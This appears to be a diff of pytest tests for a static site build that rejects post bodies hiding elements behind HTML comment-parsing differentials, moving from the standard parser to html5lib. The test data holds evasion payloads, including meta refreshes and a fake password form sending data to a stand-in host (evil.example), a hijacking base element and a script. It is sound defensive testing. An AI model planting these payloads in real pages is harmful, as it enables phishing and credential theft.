@@ -484,3 +484,68 @@ def test_the_build_will_not_empty_a_folder_that_is_not_an_output_folder(content,
         with pytest.raises(build.BuildError, match="refusing to empty"):
             build.build(content=content, out=out)
     assert (repo / "keep.txt").read_text() == "keep" and (content / "home.yaml").exists()
+
+
+# ---------------------------------------------------------------- the page is read as a browser reads it
+#
+# The checks used to read a page with the standard library's parser, which ends a comment only at `-->`. The HTML
+# specification ends it earlier: at `<!-->` and `<!--->` as a whole comment, and at `--!>`. A body that opens a
+# comment that way hid a form, a meta refresh, a base element and a script from every check, and a browser showed
+# them. The reading is now the specification's (html5lib).
+
+HIDDEN = {
+    "empty-comment-meta": '<!--><meta http-equiv="refresh" content="0;url=https://evil.example/">-->',
+    "empty-comment-form": '<!--><form action="https://evil.example/collect"><input name="pw" type="password"><button>Sign in</button></form>-->',
+    "empty-comment-base": '<!--><base href="https://evil.example/">-->',
+    "empty-comment-script": "<!--><script>alert(1)</script>-->",
+    "dash-comment-meta": '<!---><meta http-equiv="refresh" content="0;url=https://evil.example/">-->',
+    "bang-close-meta": '<!-- x --!><meta http-equiv="refresh" content="0;url=https://evil.example/">-->',
+    "cdata-meta": '<![CDATA[><meta http-equiv="refresh" content="0;url=https://evil.example/">]]>',
+    "pi-meta": '<?x><meta http-equiv="refresh" content="0;url=https://evil.example/">?>',
+    "noscript-meta": '<noscript><p title="</noscript><meta http-equiv=refresh content=0;url=https://evil.example/>">x</p></noscript>',
+}
+
+
+@pytest.mark.parametrize("name", HIDDEN)
+def test_what_a_comment_opener_hides_from_the_standard_parser_is_found(name):
+    """Each body shows an element in a browser that the standard library's parser reads as comment text."""
+    problems = build.body_problems("<p>Words.</p>\n" + HIDDEN[name])
+    assert problems and all("the body has a <" in problem for problem in problems), problems
+
+
+@pytest.mark.parametrize("name", HIDDEN)
+def test_a_post_with_one_of_them_does_not_build(content, name):
+    path = post(content, "a-post.md", ESSAY, "Words.\n\n" + HIDDEN[name])
+    message = stops(content)
+    assert str(path) in message and "the body has a <" in message, message
+
+
+def test_a_second_list_of_other_posts_after_a_comment_opener_is_counted():
+    page = '<p>x</p><!--><nav class="after">a</nav>--><nav class="after">b</nav>'
+    assert build.split_other_posts(page)[1] == 2
+    # a browser that runs scripts reads the content of a noscript as text, and one that does not reads it as markup:
+    # the list is there in the first reading and not in the second, and a page that differs so is not a page with one list
+    hidden = '<noscript><p title="</noscript><nav class=after>">x</p></noscript>'
+    assert build.list_counts(hidden) == {0, 1}
+    assert build.list_counts('<noscript>x</noscript><nav class="after">a</nav>') == {1}
+    assert build.list_counts('<nav class="after">a</nav>') == {1}
+
+
+@pytest.mark.parametrize("body", [
+    "<!-- a comment that is a comment --> <p>Words.</p>",
+    "<p>Words.</p> <!-- x -- y -->",
+    "<!-- <script>alert(1)</script> --> and the word <b>script</b>.",
+    "Text <!--",   # a comment that is never closed holds the rest of the page, and nothing is shown in it
+])
+def test_a_comment_the_specification_reads_as_a_comment_is_still_a_comment(body):
+    assert build.body_problems(body) == []
+
+
+def test_a_page_is_read_in_a_second_of_the_size_the_build_has(tmp_path):
+    """A hundred kilobytes of unclosed elements is slow in any parser of the specification (twenty thousand nested divs took
+    seven seconds), which is why a drop is limited in size; this keeps an ordinary page of the real size at milliseconds."""
+    import time
+    text = (ROOT / "content" / "bridge-2.md").read_text() * 5
+    began = time.monotonic()
+    build.scan_page(text, build.content_policy(ROOT / "static"))
+    assert time.monotonic() - began < 5
